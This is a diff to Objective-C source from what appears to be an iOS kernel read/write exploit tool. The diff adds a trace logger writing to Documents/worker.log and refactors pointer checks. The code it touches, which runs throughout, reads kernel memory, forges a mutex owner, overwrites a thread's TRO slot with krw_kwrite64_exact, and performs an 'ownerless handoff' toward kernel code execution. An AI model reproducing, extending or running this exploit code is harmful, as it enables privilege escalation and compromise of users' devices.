@@ -16,6 +16,27 @@
 #import <time.h>
 #import <unistd.h>
 
+#include <stdio.h>
+
+static void RCIOWorkerTrace(NSString *format, ...) {
+    static FILE *file;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{
+        NSString *path = [NSHomeDirectory()
+            stringByAppendingPathComponent:@"Documents/worker.log"];
+        file = fopen(path.UTF8String, "a");
+        if (file) setvbuf(file, NULL, _IONBF, 0);
+    });
+    if (!file) return;
+    va_list ap;
+    va_start(ap, format);
+    NSString *line = [[NSString alloc] initWithFormat:format arguments:ap];
+    va_end(ap);
+    fprintf(file, "%s\n", line.UTF8String);
+    fflush(file);
+    fsync(fileno(file));
+}
+
 static NSString *const RCDuoWorkerIOErrorDomain =
     @"com.0xjohnny.krw.duo-worker-io";
 static const uint16_t kDuoWorkerIOPort = 47193;
@@ -678,26 +699,22 @@ void RCDuoWorkerIOClose(RCDuoWorkerIO *io) {
 }
 
 static BOOL RCIOIsKernelPointer(uint64_t value) {
-    uint64_t normalized = value | kDuoWorkerTagMask;
-    return value != 0 &&
-        (normalized & UINT64_C(0xfffffc0000000000)) ==
-            UINT64_C(0xfffffc0000000000) &&
-        (value & kDuoWorkerVASign) != 0;
+    return RCDuoWorkerIsKernelPointer(value);
 }
 
 static uint64_t RCIOPointerForAccess(uint64_t raw) {
-    if (RCIOIsKernelPointer(raw)) return raw;
-    uint64_t value = raw & kDuoWorkerVAMask;
-    if (value & kDuoWorkerVASign) value |= ~kDuoWorkerVAMask;
-    return (value & ~kDuoWorkerTagMask) | (raw & kDuoWorkerTagMask);
+    return RCDuoWorkerCanonicalizePointer(raw);
 }
 
 static BOOL RCIOWorkerRead64(uint64_t address, uint64_t *value,
                              const char *phase) {
+    RCIOWorkerTrace(@"read_begin phase=%s addr=0x%016llx", phase, address);
     fprintf(stderr,
         "RC DUO WORKER_IO script_read phase=%s address=0x%016llx state=begin\n",
         phase, address);
     int status = krw_kreadbuf(address, value, sizeof(*value));
+    RCIOWorkerTrace(@"read_done phase=%s addr=0x%016llx status=%d value=0x%016llx",
+        phase, address, status, status == KRWStatusOK ? *value : 0);
     fprintf(stderr,
         "RC DUO WORKER_IO script_read phase=%s address=0x%016llx state=done status=%d value=0x%016llx\n",
         phase, address, status, status == KRWStatusOK ? *value : 0);
@@ -831,11 +848,14 @@ static BOOL RCIOWorkerTROScript(
         request->sequence, plan.helperThread, plan.dummyThread,
         plan.targetTro, plan.dummyMutex, plan.behavior, plan.flavor,
         hasPostWake);
+    RCIOWorkerTrace(@"plan=PASS seq=%u helper=0x%016llx dummy=0x%016llx target_tro=0x%016llx mutex=0x%016llx owner=0x%x",
+        request->sequence, plan.helperThread, plan.dummyThread, plan.targetTro, plan.dummyMutex, plan.ownerCtid);
     int status = krw_kmax64(
         plan.dummyMutex, plan.ownerCtid);
     fprintf(stderr,
         "RC DUO WORKER_IO script_owner status=%d mutex=0x%016llx owner=0x%x\n",
         status, plan.dummyMutex, plan.ownerCtid);
+    RCIOWorkerTrace(@"owner_store status=%d", status);
     ack.status = status;
     if (!RCIOTransfer(client, &ack, sizeof(ack), YES) ||
         status != KRWStatusOK) return NO;
@@ -857,6 +877,7 @@ static BOOL RCIOWorkerTROScript(
         return NO;
     }
 
+    RCIOWorkerTrace(@"start_frame=received");
     // All following kernel I/O is initiated here, with no controller request.
     usleep(100000);
     RCDuoTROResult result = {.phase = 1};
@@ -865,6 +886,7 @@ static BOOL RCIOWorkerTROScript(
     BOOL success = NO;
     BOOL readSessionOpen = NO;
     uint32_t failurePhase = 0;
+    RCIOWorkerTrace(@"read_session_begin_attempt status=%d", 0);
     status = krw_kread_bulk_session_begin();
     if (status != KRWStatusOK) {
         fprintf(stderr,
@@ -873,6 +895,7 @@ static BOOL RCIOWorkerTROScript(
         goto release_mutex;
     }
     readSessionOpen = YES;
+    RCIOWorkerTrace(@"read_session_begin_ok");
     for (unsigned attempt = 1; attempt <= 3; ++attempt) {
         result.phase = 2;
         if (RCIOWorkerRead64(plan.helperThread +
@@ -882,9 +905,15 @@ static BOOL RCIOWorkerTROScript(
                 RCIOWorkerRead64(kstack + o->arm_kernel_saved_state_sp,
                     &savedSP, "saved-sp")) {
                 result.kernelSP = RCIOPointerForAccess(savedSP);
-                if (RCIOIsKernelPointer(result.kernelSP)) break;
+                if (RCIOIsKernelPointer(result.kernelSP)) {
+                    RCIOWorkerTrace(@"kstack_ok attempt=%u kstack=0x%016llx sp=0x%016llx",
+                        attempt, kstack, result.kernelSP);
+                    break;
+                }
             }
         }
+        RCIOWorkerTrace(@"kstack_read attempt=%u raw=0x%016llx kstack=0x%016llx savedSP=0x%016llx",
+            attempt, raw, kstack, savedSP);
         fprintf(stderr,
             "RC DUO WORKER_IO script_wait_helper attempt=%u raw=0x%016llx\n",
             attempt, raw);
@@ -900,11 +929,14 @@ static BOOL RCIOWorkerTROScript(
                           "saved-mask") ||
         result.savedTro != plan.dummyTro ||
         result.savedMask != plan.masks) {
+        RCIOWorkerTrace(@"signature=FAIL tro=0x%016llx mask=0x%016llx exp_tro=0x%016llx exp_mask=0x%016llx",
+            result.savedTro, result.savedMask, plan.dummyTro, plan.masks);
         fprintf(stderr,
             "RC DUO WORKER_IO script_signature=FAIL tro=0x%016llx mask=0x%016llx expected_tro=0x%016llx expected_mask=0x%016llx\n",
             result.savedTro, result.savedMask, plan.dummyTro, plan.masks);
         goto release_mutex;
     }
+    RCIOWorkerTrace(@"signature=PASS sp=0x%016llx slot=0x%016llx", result.kernelSP, result.troSlot);
     fprintf(stderr,
         "RC DUO WORKER_IO script_signature=PASS sp=0x%016llx slot=0x%016llx\n",
         result.kernelSP, result.troSlot);
@@ -918,6 +950,7 @@ static BOOL RCIOWorkerTROScript(
     }
     result.phase = 4;
     result.flags |= RCDuoTROResultRetargetAttempted;
+    RCIOWorkerTrace(@"retarget_begin slot=0x%016llx to=0x%016llx", result.troSlot, plan.targetTro);
     status = krw_kwrite64_exact(result.troSlot, plan.targetTro);
     fprintf(stderr,
         "RC DUO WORKER_IO script_retarget status=%d slot=0x%016llx\n",
@@ -932,6 +965,7 @@ static BOOL RCIOWorkerTROScript(
      * directly to Cyanide's ownerless handoff.  If either exact store were not
      * to land, the later helper/guard proof fails closed without dispatching a
      * target PC. */
+    RCIOWorkerTrace(@"handoff_begin mutex=0x%016llx", plan.dummyMutex);
     result.phase = 6;
     status = krw_kwrite64_exact(
         plan.dummyMutex, UINT64_C(0x0000000040000000));
@@ -940,11 +974,13 @@ static BOOL RCIOWorkerTROScript(
         status, plan.dummyMutex);
     if (status != KRWStatusOK) goto complete;
     result.flags |= RCDuoTROResultOwnerless;
+    RCIOWorkerTrace(@"quiesce_begin");
     result.phase = 7;
     status = krw_transport_quiesce(180000);
     fprintf(stderr,
         "RC DUO WORKER_IO script_quiesce status=%d\n", status);
     if (status == KRWStatusOK) result.flags |= RCDuoTROResultQuiesced;
+    RCIOWorkerTrace(@"quiesce_end status=%d flags=0x%x", status, result.flags);
     success = (result.flags & (RCDuoTROResultRetargeted |
                               RCDuoTROResultOwnerless |
                               RCDuoTROResultQuiesced)) ==
@@ -955,6 +991,7 @@ static BOOL RCIOWorkerTROScript(
 
     /* Recovery path for a failed stack signature or retarget store. */
 release_mutex:
+    RCIOWorkerTrace(@"release_mutex phase=%u flags=0x%x", result.phase, result.flags);
     // A failed stack signature still leaves the helper asleep behind the
     // forged owner. Release that lock whenever its complete parked state is
     // observed, so the controller can wake and join the owned helper.
@@ -1055,6 +1092,8 @@ complete:;
     int finalStatus = success ? KRWStatusOK : KRWStatusPrimitiveFailed;
     if (success && hasPostWake)
         result.flags |= RCDuoTROResultPostWakeArmed;
+    RCIOWorkerTrace(@"complete status=%d phase=%u flags=0x%x sp=0x%016llx slot=0x%016llx",
+        finalStatus, result.phase, result.flags, result.kernelSP, result.troSlot);
     fprintf(stderr,
         "RC DUO WORKER_IO script_result status=%d phase=%u flags=0x%x sp=0x%016llx slot=0x%016llx handoff=0x%016llx\n",
         finalStatus, result.phase, result.flags, result.kernelSP,
